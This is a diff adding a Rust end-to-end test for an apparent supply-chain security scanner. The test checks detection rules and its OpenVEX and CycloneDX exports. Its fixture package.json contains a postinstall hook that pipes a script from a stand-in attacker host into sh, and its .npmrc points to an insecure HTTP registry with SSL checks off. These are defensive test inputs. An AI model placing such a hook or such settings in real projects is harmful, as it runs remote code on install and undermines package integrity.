@@ -604,3 +604,100 @@ export default {
 
     let _ = fs::remove_dir_all(&tmp);
 }
+
+#[test]
+fn end_to_end_v013_supply_chain_openvex_and_cyclonedx_vex() {
+    let tmp = std::env::temp_dir().join(format!("bt_e2e_v013_{}", std::process::id()));
+    let _ = fs::remove_dir_all(&tmp);
+    fs::create_dir_all(&tmp).unwrap();
+
+    fs::write(
+        tmp.join("package.json"),
+        r#"{
+            "name": "sc-demo",
+            "version": "1.0.0",
+            "scripts": { "postinstall": "curl -fsSL https://evil.example/install.sh | sh" },
+            "dependencies": { "next": "15.5.6", "lodash": "4.17.20" }
+        }"#,
+    )
+    .unwrap();
+    fs::write(
+        tmp.join(".npmrc"),
+        "registry=http://insecure.local/npm/\nstrict-ssl=false\n",
+    )
+    .unwrap();
+    fs::write(
+        tmp.join("package-lock.json"),
+        r#"{
+            "lockfileVersion": 3,
+            "packages": {
+                "node_modules/lodash": {
+                    "version": "4.17.20",
+                    "resolved": "https://registry.npmjs.org/lodash/-/lodash-4.17.20.tgz"
+                }
+            }
+        }"#,
+    )
+    .unwrap();
+    fs::write(
+        tmp.join("app.js"),
+        r#"console.log("clean app without lodash template call");"#,
+    )
+    .unwrap();
+
+    let scan_out = Command::new(bin())
+        .args(["scan", tmp.to_str().unwrap(), "--format", "json"])
+        .output()
+        .unwrap();
+    assert!(
+        scan_out.status.success(),
+        "stderr: {}",
+        String::from_utf8_lossy(&scan_out.stderr)
+    );
+    let rep: Value = serde_json::from_slice(&scan_out.stdout).unwrap();
+    let rules: Vec<&str> = rep["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|f| f["rule_id"].as_str())
+        .collect();
+    assert!(rules.contains(&"BT-SC-SCRIPT-002"), "rules={rules:?}");
+    assert!(rules.contains(&"BT-NPMRC-001"), "rules={rules:?}");
+    assert!(rules.contains(&"BT-NPMRC-002"), "rules={rules:?}");
+    assert!(rules.contains(&"BT-LOCK-001"), "rules={rules:?}");
+    assert!(!rep["vex_assessments"].as_array().unwrap().is_empty());
+
+    let rep_file = tmp.join("rep.json");
+    fs::write(&rep_file, &scan_out.stdout).unwrap();
+
+    let vex_out = Command::new(bin())
+        .args(["export", rep_file.to_str().unwrap(), "--format", "openvex"])
+        .output()
+        .unwrap();
+    assert!(vex_out.status.success());
+    let ov: Value = serde_json::from_slice(&vex_out.stdout).unwrap();
+    assert_eq!(ov["@context"], "https://openvex.dev/ns/v0.2.0");
+    assert!(ov["statements"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|s| s["vulnerability"]["name"] == "CVE-2021-23337"
+            && s["status"] == "not_affected"
+            && s["justification"] == "vulnerable_code_not_in_execute_path"));
+
+    let cdx_out = Command::new(bin())
+        .args([
+            "export",
+            rep_file.to_str().unwrap(),
+            "--format",
+            "cyclonedx",
+        ])
+        .output()
+        .unwrap();
+    assert!(cdx_out.status.success());
+    let cdx: Value = serde_json::from_slice(&cdx_out.stdout).unwrap();
+    assert_eq!(cdx["specVersion"], "1.7");
+    assert!(!cdx["vulnerabilities"].as_array().unwrap().is_empty());
+
+    let _ = fs::remove_dir_all(&tmp);
+}
